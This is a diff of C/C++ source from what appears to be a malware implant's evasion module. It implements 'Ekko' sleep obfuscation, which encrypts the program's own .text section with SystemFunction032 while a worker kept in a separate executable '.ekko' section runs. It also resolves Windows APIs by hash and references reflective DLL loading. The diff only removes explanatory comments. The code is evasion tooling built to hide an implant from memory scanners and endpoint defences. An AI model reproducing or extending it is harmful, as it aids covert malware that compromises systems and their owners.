@@ -3,8 +3,7 @@
 #include "api_resolver/resolver.h"
 #include "Utils/obfuscate.h"
 #include "evasion/sleeping/ekko.h"
-
-// ===== local types =====
+ 
 typedef struct _EKKO_USTRING {
     ULONG Length;
     ULONG MaximumLength;
@@ -22,7 +21,7 @@ typedef HANDLE   (WINAPI *pEkkoCreateEventW)(LPSECURITY_ATTRIBUTES, BOOL, BOOL, 
 typedef BOOL     (WINAPI *pEkkoSetEvent)(HANDLE);
 typedef DWORD    (WINAPI *pEkkoWaitForSingleObject)(HANDLE, DWORD);
 
-// ===== worker context + worker =====
+ 
 typedef struct _EKKO_CTX {
     EKKO_USTRING img;
     EKKO_USTRING key;
@@ -38,10 +37,7 @@ typedef struct _EKKO_CTX {
     pEkkoSetEvent             se;
 } EKKO_CTX;
 
-// The worker runs on the timer-queue thread. It is compiled into its own
-// section (".ekko", NOT ".text") so it stays executable while ".text" is
-// encrypted. It must be position-independent: it only uses the context
-// pointer it receives as first argument, never any global.
+ 
 #if defined(_MSC_VER)
 #pragma code_seg(".ekko")
 #else
@@ -71,8 +67,7 @@ static pEkkoSystemFunction032      g_ekkoSystemFunction032     = nullptr;
 static bool  g_ekkoInit  = false;
 static PVOID g_ekkoBase  = nullptr;
 static SIZE_T g_ekkoSize = 0;
-
-// ===== helpers =====
+ 
 static BYTE* FindSection(HMODULE h, const char* name, DWORD* outSize) {
     auto* pDos = (PIMAGE_DOS_HEADER)h;
     if (!h || pDos->e_magic != IMAGE_DOS_SIGNATURE) return nullptr;
@@ -134,9 +129,7 @@ bool InitEkko() {
         return false;
     }
 
-    // Resolve the main module. In a reflective DLL GetModuleHandleW(NULL) is the
-    // host process, and the worker won't live inside it -> bail out (unsafe to
-    // encrypt the host's .text).
+ 
     pEkkoGetModuleHandleW GetModW = (pEkkoGetModuleHandleW)GetExportByHash(k32, H_GETMODULEHANDLEW);
     if (!GetModW) return false;
 
@@ -156,8 +149,7 @@ bool InitEkko() {
 
     if (!ResolveSystemFunction032()) return false;
 
-    // ".text" is the encryption target, ".ekko" holds the worker and must be
-    // executable.
+     
     DWORD textSize = 0;
     BYTE* textSec  = FindSection(hSelf, ".text", &textSize);
     DWORD ekkoSize = 0;
